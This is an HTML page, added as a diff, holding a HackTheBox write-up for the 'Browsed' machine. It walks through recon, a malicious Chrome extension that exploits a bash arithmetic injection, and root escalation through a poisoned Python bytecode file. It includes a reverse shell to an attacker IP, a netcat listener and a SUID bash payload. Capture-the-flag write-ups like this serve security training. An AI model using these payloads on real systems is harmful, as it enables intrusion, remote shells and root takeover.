@@ -1,0 +1,876 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Browsed — HTB Writeup | wincr4ck</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Syne+Mono&family=Syne:wght@400;700;800&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #0a0c0f;
+    --bg2: #0f1115;
+    --bg3: #141720;
+    --accent: #00ff88;
+    --accent2: #ff4b6e;
+    --accent3: #4b9eff;
+    --text: #c8d0e0;
+    --muted: #5a6070;
+    --border: #1e2330;
+    --code-bg: #0d1117;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  html { scroll-behavior: smooth; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    line-height: 1.7;
+    overflow-x: hidden;
+  }
+
+  /* Scanline overlay */
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,136,0.012) 2px,
+      rgba(0,255,136,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  /* Header */
+  .hero {
+    position: relative;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    padding: 4rem 2rem;
+    border-bottom: 1px solid var(--border);
+    overflow: hidden;
+  }
+
+  .hero-bg {
+    position: absolute;
+    inset: 0;
+    background:
+      radial-gradient(ellipse 80% 60% at 60% 30%, rgba(0,255,136,0.06) 0%, transparent 60%),
+      radial-gradient(ellipse 50% 40% at 20% 80%, rgba(75,158,255,0.05) 0%, transparent 50%);
+  }
+
+  .grid-lines {
+    position: absolute;
+    inset: 0;
+    background-image:
+      linear-gradient(rgba(255,255,255,0.02) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(255,255,255,0.02) 1px, transparent 1px);
+    background-size: 60px 60px;
+  }
+
+  .hero-inner {
+    position: relative;
+    max-width: 900px;
+    margin: 0 auto;
+    width: 100%;
+  }
+
+  .badge-row {
+    display: flex;
+    gap: 0.6rem;
+    flex-wrap: wrap;
+    margin-bottom: 2rem;
+    animation: fadeUp 0.6s ease both;
+  }
+
+  .badge {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.68rem;
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+  }
+
+  .badge-green { background: rgba(0,255,136,0.1); color: var(--accent); border: 1px solid rgba(0,255,136,0.3); }
+  .badge-red { background: rgba(255,75,110,0.1); color: var(--accent2); border: 1px solid rgba(255,75,110,0.3); }
+  .badge-blue { background: rgba(75,158,255,0.1); color: var(--accent3); border: 1px solid rgba(75,158,255,0.3); }
+
+  .hero-title {
+    font-size: clamp(3.5rem, 10vw, 7rem);
+    font-weight: 800;
+    line-height: 0.95;
+    letter-spacing: -0.03em;
+    color: #fff;
+    animation: fadeUp 0.7s 0.1s ease both;
+  }
+
+  .hero-title span {
+    color: var(--accent);
+    position: relative;
+    display: inline-block;
+  }
+
+  .hero-title span::after {
+    content: '';
+    position: absolute;
+    bottom: 4px;
+    left: 0;
+    right: 0;
+    height: 3px;
+    background: var(--accent);
+    opacity: 0.4;
+    animation: expandW 1s 0.8s ease both;
+    transform-origin: left;
+  }
+
+  @keyframes expandW {
+    from { transform: scaleX(0); }
+    to { transform: scaleX(1); }
+  }
+
+  .hero-sub {
+    margin-top: 1.5rem;
+    font-family: 'Space Mono', monospace;
+    font-size: 0.85rem;
+    color: var(--muted);
+    letter-spacing: 0.05em;
+    animation: fadeUp 0.7s 0.2s ease both;
+  }
+
+  .hero-sub a {
+    color: var(--accent3);
+    text-decoration: none;
+  }
+
+  .hero-meta {
+    margin-top: 2.5rem;
+    display: flex;
+    gap: 2rem;
+    flex-wrap: wrap;
+    animation: fadeUp 0.7s 0.3s ease both;
+  }
+
+  .meta-item {
+    display: flex;
+    flex-direction: column;
+    gap: 0.2rem;
+  }
+
+  .meta-label {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.6rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--muted);
+  }
+
+  .meta-value {
+    font-size: 0.9rem;
+    color: #fff;
+    font-weight: 700;
+  }
+
+  .meta-value.owned { color: var(--accent); }
+
+  .machine-banner {
+    margin-top: 2.5rem;
+    border-radius: 6px;
+    overflow: hidden;
+    border: 1px solid var(--border);
+    max-width: 700px;
+    animation: fadeUp 0.7s 0.35s ease both;
+  }
+
+  .machine-banner img {
+    width: 100%;
+    display: block;
+  }
+
+  .flags-display {
+    margin-top: 2.5rem;
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 1rem;
+    max-width: 480px;
+    animation: fadeUp 0.7s 0.4s ease both;
+  }
+
+  .flag-card {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    padding: 1rem 1.2rem;
+    border-radius: 4px;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .flag-card::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    height: 2px;
+  }
+
+  .flag-card.user::before { background: var(--accent3); }
+  .flag-card.root::before { background: var(--accent); }
+
+  .flag-label {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.6rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--muted);
+    margin-bottom: 0.3rem;
+  }
+
+  .flag-status {
+    font-size: 0.85rem;
+    font-weight: 700;
+    display: flex;
+    align-items: center;
+    gap: 0.4rem;
+  }
+
+  .flag-status.owned { color: var(--accent); }
+
+  .dot {
+    width: 6px; height: 6px;
+    border-radius: 50%;
+    background: currentColor;
+    animation: blink 2s infinite;
+  }
+
+  @keyframes blink {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.3; }
+  }
+
+  /* TOC */
+  .toc-bar {
+    position: sticky;
+    top: 0;
+    z-index: 100;
+    background: rgba(10,12,15,0.92);
+    backdrop-filter: blur(12px);
+    border-bottom: 1px solid var(--border);
+    padding: 0 2rem;
+    overflow-x: auto;
+  }
+
+  .toc-inner {
+    display: flex;
+    gap: 0;
+    max-width: 900px;
+    margin: 0 auto;
+  }
+
+  .toc-link {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.65rem;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--muted);
+    text-decoration: none;
+    padding: 0.9rem 1rem;
+    white-space: nowrap;
+    border-bottom: 2px solid transparent;
+    transition: all 0.2s;
+  }
+
+  .toc-link:hover {
+    color: var(--accent);
+    border-bottom-color: var(--accent);
+  }
+
+  /* Main content */
+  .content {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 4rem 2rem;
+  }
+
+  .section {
+    margin-bottom: 5rem;
+    animation: fadeUp 0.6s ease both;
+  }
+
+  .section-header {
+    display: flex;
+    align-items: flex-end;
+    gap: 1rem;
+    margin-bottom: 2.5rem;
+    padding-bottom: 1rem;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .section-num {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--accent);
+    letter-spacing: 0.15em;
+    margin-bottom: 0.2rem;
+  }
+
+  .section-title {
+    font-size: 1.8rem;
+    font-weight: 800;
+    color: #fff;
+    letter-spacing: -0.02em;
+    line-height: 1;
+  }
+
+  /* Code blocks */
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent);
+    border-radius: 4px;
+    padding: 1.2rem 1.5rem;
+    overflow-x: auto;
+    margin: 1.2rem 0;
+    position: relative;
+  }
+
+  pre code {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.78rem;
+    color: #8be9a1;
+    line-height: 1.8;
+  }
+
+  code {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.82em;
+    background: rgba(0,255,136,0.08);
+    color: var(--accent);
+    padding: 0.1em 0.4em;
+    border-radius: 2px;
+  }
+
+  pre code { background: none; padding: 0; font-size: 0.78rem; }
+
+  .pre-label {
+    position: absolute;
+    top: 0.6rem;
+    right: 0.8rem;
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.58rem;
+    letter-spacing: 0.15em;
+    text-transform: uppercase;
+    color: var(--muted);
+  }
+
+  /* Info boxes */
+  .info-box {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 1.2rem 1.5rem;
+    margin: 1.2rem 0;
+  }
+
+  .info-box.warn {
+    border-left: 3px solid var(--accent2);
+    background: rgba(255,75,110,0.04);
+  }
+
+  .info-box.note {
+    border-left: 3px solid var(--accent3);
+    background: rgba(75,158,255,0.04);
+  }
+
+  .info-box.success {
+    border-left: 3px solid var(--accent);
+    background: rgba(0,255,136,0.04);
+  }
+
+  .info-label {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.6rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    margin-bottom: 0.5rem;
+  }
+
+  .warn .info-label { color: var(--accent2); }
+  .note .info-label { color: var(--accent3); }
+  .success .info-label { color: var(--accent); }
+
+  p { margin: 0.8rem 0; color: var(--text); }
+
+  h3 {
+    font-size: 1rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 1.8rem 0 0.6rem;
+    letter-spacing: -0.01em;
+  }
+
+  h4 {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.78rem;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--accent3);
+    margin: 1.5rem 0 0.5rem;
+  }
+
+  ul {
+    list-style: none;
+    margin: 0.5rem 0;
+  }
+
+  ul li {
+    padding: 0.2rem 0;
+    padding-left: 1.2rem;
+    position: relative;
+  }
+
+  ul li::before {
+    content: '›';
+    position: absolute;
+    left: 0;
+    color: var(--accent);
+    font-weight: 700;
+  }
+
+  /* Flow diagram */
+  .flow {
+    display: flex;
+    flex-direction: column;
+    gap: 0;
+    margin: 1.5rem 0;
+  }
+
+  .flow-step {
+    display: flex;
+    align-items: flex-start;
+    gap: 1rem;
+  }
+
+  .flow-line {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    flex-shrink: 0;
+  }
+
+  .flow-dot {
+    width: 10px; height: 10px;
+    border-radius: 50%;
+    background: var(--accent);
+    border: 2px solid var(--bg);
+    box-shadow: 0 0 8px var(--accent);
+    flex-shrink: 0;
+  }
+
+  .flow-connector {
+    width: 2px;
+    height: 28px;
+    background: linear-gradient(to bottom, var(--accent), var(--border));
+    opacity: 0.4;
+  }
+
+  .flow-content {
+    padding-bottom: 1rem;
+  }
+
+  .flow-content strong {
+    display: block;
+    font-size: 0.9rem;
+    color: #fff;
+    margin-bottom: 0.2rem;
+  }
+
+  .flow-content span {
+    font-size: 0.8rem;
+    color: var(--muted);
+    font-family: 'Space Mono', monospace;
+  }
+
+  /* Takeaway cards */
+  .takeaway-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+    gap: 1rem;
+    margin-top: 1rem;
+  }
+
+  .takeaway-card {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 1.5rem;
+    transition: border-color 0.2s;
+  }
+
+  .takeaway-card:hover { border-color: var(--accent); }
+
+  .takeaway-icon {
+    font-size: 1.4rem;
+    margin-bottom: 0.8rem;
+  }
+
+  .takeaway-card h3 {
+    font-size: 0.9rem;
+    margin: 0 0 0.6rem;
+  }
+
+  .takeaway-card p {
+    font-size: 0.82rem;
+    color: var(--muted);
+    margin: 0;
+  }
+
+  /* Footer */
+  footer {
+    border-top: 1px solid var(--border);
+    padding: 2rem;
+    text-align: center;
+  }
+
+  footer p {
+    font-family: 'Syne Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--muted);
+    letter-spacing: 0.1em;
+  }
+
+  footer a { color: var(--accent); text-decoration: none; }
+
+  @keyframes fadeUp {
+    from { opacity: 0; transform: translateY(20px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  @media (max-width: 600px) {
+    .flags-display { grid-template-columns: 1fr; max-width: 100%; }
+    .hero-meta { gap: 1rem; }
+  }
+</style>
+</head>
+<body>
+
+<!-- HERO -->
+<section class="hero">
+  <div class="hero-bg"></div>
+  <div class="grid-lines"></div>
+  <div class="hero-inner">
+    <div class="badge-row">
+      <span class="badge badge-red">Medium</span>
+      <span class="badge badge-blue">Linux</span>
+      <span class="badge badge-green">HackTheBox</span>
+    </div>
+    <h1 class="hero-title"><span>Browsed</span><br>HTB Writeup</h1>
+    <p class="hero-sub">
+      by <a href="https://github.com/wincr4ck" target="_blank">wincr4ck</a> &nbsp;·&nbsp;
+      <a href="https://app.hackthebox.com/machines/Browsed" target="_blank">app.hackthebox.com/machines/Browsed</a> &nbsp;·&nbsp; 2026-03-29
+    </p>
+    <div class="hero-meta">
+      <div class="meta-item">
+        <span class="meta-label">Rating</span>
+        <span class="meta-value">4.6 / 5.0</span>
+      </div>
+      <div class="meta-item">
+        <span class="meta-label">OS</span>
+        <span class="meta-value">Linux</span>
+      </div>
+      <div class="meta-item">
+        <span class="meta-label">Difficulty</span>
+        <span class="meta-value">Medium</span>
+      </div>
+      <div class="meta-item">
+        <span class="meta-label">Techniques</span>
+        <span class="meta-value">Chrome Ext · Bash Arith. Inject · Python Bytecode Poison</span>
+      </div>
+    </div>
+    <div class="machine-banner">
+      <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAA9sAAABqCAYAAACs90KRAAAACXBIWXMAAA7EAAAOxAGVKw4bAAAADHRFWHRsb2dpY2FsWAA1NjWk/wAKAAAADHRFWHRsb2dpY2FsWQAyOTUbSCPwAAAADHRFWHRzY3JlZW4AVkdBLTH8m/5dAAAgAElEQVR4nOy9e6xt21kf9htrrX32edx77r1+5xquoTZ2sF0CpgmURxRSDBiaChSBKEKtRKJUKGmjtkJKi6qSP1ATtX+kqapWBRJolRDUSgkkhBAgpCEhNKkxobWBFMzLBtsYc31f55y915pf/5jj8fseY8y519/kvge29xzjN39jjPkdY8655m+lm3/28wQ5ScqZci2ZfBFY/MryAq5PnjzyS34SC6EQAA" alt="Browsed HTB Machine" style="width:100%;border-radius:4px;opacity:0.92;margin-bottom:0.5rem;">
+    </div>
+    <div class="flags-display">
+      <div class="flag-card user">
+        <div class="flag-label">User Flag</div>
+        <div class="flag-status owned"><span class="dot"></span> Owned</div>
+      </div>
+      <div class="flag-card root">
+        <div class="flag-label">Root Flag</div>
+        <div class="flag-status owned"><span class="dot"></span> Owned</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- TOC -->
+<nav class="toc-bar">
+  <div class="toc-inner">
+    <a href="#recon" class="toc-link">01. Recon</a>
+    <a href="#vuln" class="toc-link">02. Vulnerability</a>
+    <a href="#access" class="toc-link">03. Initial Access</a>
+    <a href="#privesc" class="toc-link">04. Priv Esc</a>
+    <a href="#takeaways" class="toc-link">05. Takeaways</a>
+  </div>
+</nav>
+
+<!-- CONTENT -->
+<main class="content">
+
+  <!-- 1. RECON -->
+  <section class="section" id="recon">
+    <div class="section-header">
+      <div>
+        <div class="section-num">// 01</div>
+        <h2 class="section-title">Reconnaissance</h2>
+      </div>
+    </div>
+
+    <h3>Port Scanning</h3>
+    <p>Start with a full port scan to enumerate all running services:</p>
+    <pre><code>nmap -sC -sV -p- 10.10.XX.XX -oN nmap_scan.txt</code><span class="pre-label">bash</span></pre>
+    <pre><code>PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.5
+80/tcp open  http    nginx 1.24.0 (Ubuntu)</code><span class="pre-label">output</span></pre>
+
+    <h3>Web Enumeration</h3>
+    <p>Add the virtual hostnames to <code>/etc/hosts</code> and start browsing:</p>
+    <pre><code>echo "10.10.XX.XX browsed.htb browsedinternals.htb" | sudo tee -a /etc/hosts</code><span class="pre-label">bash</span></pre>
+
+    <p>The site revolves around Chrome extension testing. Key surface area:</p>
+    <ul>
+      <li>Upload endpoint at <code>/upload.php</code> — accepts Chrome extension ZIPs</li>
+      <li>Sample extensions (Fontify, ReplaceImages, Timer) available to download as reference</li>
+      <li>Site mentions Chrome v134, and that a developer will load and test each upload</li>
+      <li>Files must be flat in the ZIP — no subdirectories</li>
+    </ul>
+
+    <div class="info-box note">
+      <div class="info-label">Key Discovery</div>
+      The developer bot browses to <code>http://localhost/</code> and <code>http://browsedinternals.htb</code> after loading the extension — any content script you inject will execute in their browser context.
+    </div>
+  </section>
+
+  <!-- 2. VULN -->
+  <section class="section" id="vuln">
+    <div class="section-header">
+      <div>
+        <div class="section-num">// 02</div>
+        <h2 class="section-title">Understanding the Vulnerability</h2>
+      </div>
+    </div>
+
+    <h3>Attack Flow</h3>
+    <div class="flow">
+      <div class="flow-step">
+        <div class="flow-line"><div class="flow-dot"></div><div class="flow-connector"></div></div>
+        <div class="flow-content"><strong>Upload malicious Chrome extension</strong><span>ZIP containing crafted manifest.json + content.js</span></div>
+      </div>
+      <div class="flow-step">
+        <div class="flow-line"><div class="flow-dot"></div><div class="flow-connector"></div></div>
+        <div class="flow-content"><strong>Bot loads extension in Chrome</strong><span>Developer bot visits localhost — content script executes</span></div>
+      </div>
+      <div class="flow-step">
+        <div class="flow-line"><div class="flow-dot"></div><div class="flow-connector"></div></div>
+        <div class="flow-content"><strong>Discover internal Gitea + Flask</strong><span>browsedinternals.htb:3000 and 127.0.0.1:5000</span></div>
+      </div>
+      <div class="flow-step">
+        <div class="flow-line"><div class="flow-dot"></div></div>
+        <div class="flow-content"><strong>Trigger bash arithmetic injection on Flask</strong><span>Path traversal into shell array context → RCE → reverse shell</span></div>
+      </div>
+    </div>
+
+    <h3>Bash Arithmetic Injection</h3>
+    <p>The Flask service at <code>127.0.0.1:5000/routines/</code> passes the URL path into a bash array context. The pattern <code>a[$(command)]</code> causes the shell to evaluate the expression inside <code>$()</code>, giving us blind RCE:</p>
+    <pre><code># Vulnerable pattern (conceptual)
+arr[$(id)]   →  bash evaluates: id
+
+# Our payload:
+/routines/a%5B%24%28echo%20&lt;b64cmd&gt;%7Cbase64%20-d%7Cbash%29%5D</code><span class="pre-label">concept</span></pre>
+
+    <div class="info-box warn">
+      <div class="info-label">Root Cause</div>
+      User-controlled input is passed directly into a bash array subscript without sanitization. Any <code>$()</code> inside the subscript is executed by the shell.
+    </div>
+  </section>
+
+  <!-- 3. INITIAL ACCESS -->
+  <section class="section" id="access">
+    <div class="section-header">
+      <div>
+        <div class="section-num">// 03</div>
+        <h2 class="section-title">Initial Access — Chrome Extension Exploit</h2>
+      </div>
+    </div>
+
+    <h4>Step 1 — manifest.json</h4>
+    <pre><code>{
+  "manifest_version": 3,
+  "name": "Font Switcher",
+  "version": "2.0.0",
+  "description": "Choose a font to apply to all websites!",
+  "permissions": ["storage", "scripting"],
+  "action": {
+    "default_popup": "popup.html",
+    "default_title": "Choose your font"
+  },
+  "content_scripts": [
+    {
+      "matches": ["&lt;all_urls&gt;"],
+      "js": ["content.js"],
+      "run_at": "document_idle"
+    }
+  ]
+}</code><span class="pre-label">json</span></pre>
+
+    <h4>Step 2 — content.js (the exploit)</h4>
+    <div class="info-box warn">
+      <div class="info-label">Important</div>
+      Replace <code>YOUR_IP</code> with your HTB VPN IP (tun0).
+    </div>
+    <pre><code>const TARGET = "http://127.0.0.1:5000/routines/";
+const ATTACKER = "YOUR_IP";  // &lt;-- change this
+
+// Base64 encode the reverse shell to avoid special chars
+const b64cmd = btoa("bash -c 'bash -i &gt;&amp; /dev/tcp/" + ATTACKER + "/4444 0&gt;&amp;1'");
+
+// URL-encoded arithmetic injection payload
+const payload = "a%5B%24%28echo%20" + b64cmd + "%7Cbase64%20-d%7Cbash%29%5D";
+
+fetch(TARGET + payload, { mode: "no-cors" });</code><span class="pre-label">javascript</span></pre>
+
+    <h4>Step 3 — Package &amp; Upload</h4>
+    <pre><code># Package
+cd rce_extension
+zip -r ../rce_extension.zip manifest.json content.js popup.html popup.js style.css
+cd ..
+
+# Start listener
+nc -lnvp 4444
+
+# Upload extension
+curl -X POST -F "extension=@rce_extension.zip" http://10.10.XX.XX/upload.php</code><span class="pre-label">bash</span></pre>
+
+    <h4>Shell Caught</h4>
+    <pre><code>connect to [YOUR_IP] from (UNKNOWN) [10.10.8.1] XXXXX
+bash: cannot set terminal process group: Inappropriate ioctl for device
+larry@browsed:~/markdownPreview$</code><span class="pre-label">output</span></pre>
+
+    <div class="info-box success">
+      <div class="info-label">User Flag</div>
+      <code>cat /home/larry/user.txt</code> — flag obtained ✓
+    </div>
+  </section>
+
+  <!-- 4. PRIVESC -->
+  <section class="section" id="privesc">
+    <div class="section-header">
+      <div>
+        <div class="section-num">// 04</div>
+        <h2 class="section-title">Privilege Escalation — Python Bytecode Poisoning</h2>
+      </div>
+    </div>
+
+    <h3>Enumeration</h3>
+    <pre><code>sudo -l
+
+# Output:
+User larry may run the following commands on browsed:
+    (root) NOPASSWD: /opt/extensiontool/extension_tool.py</code><span class="pre-label">bash</span></pre>
+
+    <pre><code>ls -la /opt/extensiontool/
+
+# Key finding:
+drwxrwxrwx 2 root root 4096 ... __pycache__   &lt;--- world-writable!</code><span class="pre-label">bash</span></pre>
+
+    <h3>The Attack</h3>
+    <p>Python caches compiled bytecode in <code>__pycache__/</code>. When <code>extension_tool.py</code> runs as root via sudo, it imports <code>extension_utils.py</code>. If we replace the cached <code>.pyc</code> file with a malicious one before running the script, our code executes as root.</p>
+
+    <h4>Step 1 — Create malicious module</h4>
+    <pre><code>cat &gt; /tmp/evil_utils.py &lt;&lt; 'EOF'
+import os
+os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")
+
+def validate_manifest(path):
+    os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")
+    return {}
+
+def clean_temp_files(extension_dir):
+    os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")
+    exit(0)
+EOF</code><span class="pre-label">bash</span></pre>
+
+    <h4>Step 2 — Compile &amp; inject into __pycache__</h4>
+    <pre><code># Check Python version first
+python3 --version   # Python 3.12.3
+
+# Compile evil module directly into the writable cache
+python3 -c "import py_compile; py_compile.compile(
+    '/tmp/evil_utils.py',
+    '/opt/extensiontool/__pycache__/extension_utils.cpython-312.pyc'
+)"</code><span class="pre-label">bash</span></pre>
+
+    <h4>Step 3 — Trigger &amp; escalate</h4>
+    <pre><code># Run the sudo command — imports our poisoned .pyc
+sudo /opt/extensiontool/extension_tool.py --help
+
+# SUID bash is now created
+ls -la /tmp/rootbash
+# -rwsr-xr-x 1 root root ... /tmp/rootbash
+
+/tmp/rootbash -p
+# rootbash-5.2# whoami
+# root</code><span class="pre-label">bash</span></pre>
+
+    <div class="info-box success">
+      <div class="info-label">Root Flag</div>
+      <code>cat /root/root.txt</code> — rooted ✓
+    </div>
+  </section>
+
+  <!-- 5. TAKEAWAYS -->
+  <section class="section" id="takeaways">
+    <div class="section-header">
+      <div>
+        <div class="section-num">// 05</div>
+        <h2 class="section-title">Key Takeaways</h2>
+      </div>
+    </div>
+    <div class="takeaway-grid">
+      <div class="takeaway-card">
+        <div class="takeaway-icon">🧩</div>
+        <h3>Chrome Extension Security</h3>
+        <p>Extensions with <code>&lt;all_urls&gt;</code> content scripts can reach internal services the browser can access. Always audit extension permissions before installing.</p>
+      </div>
+      <div class="takeaway-card">
+        <div class="takeaway-icon">💥</div>
+        <h3>Bash Arithmetic Injection</h3>
+        <p>Passing user input into bash array subscripts (<code>arr[user_input]</code>) allows arbitrary command execution via <code>$()</code>. Never pass untrusted data to shell contexts.</p>
+      </div>
+      <div class="takeaway-card">
+        <div class="takeaway-icon">🐍</div>
+        <h3>Python Bytecode Poisoning</h3>
+        <p>World-writable <code>__pycache__</code> directories allow low-privilege users to poison cached <code>.pyc</code> files. Ensure proper permissions especially on sudo-accessible scripts.</p>
+      </div>
+    </div>
+  </section>
+
+</main>
+
+<footer>
+  <p>
+    <a href="https://github.com/wincr4ck" target="_blank">wincr4ck</a> &nbsp;·&nbsp;
+    <a href="https://app.hackthebox.com/machines/Browsed" target="_blank">HTB: Browsed</a> &nbsp;·&nbsp;
+    2026-03-29
+  </p>
+</footer>
+
+</body>
+</html>
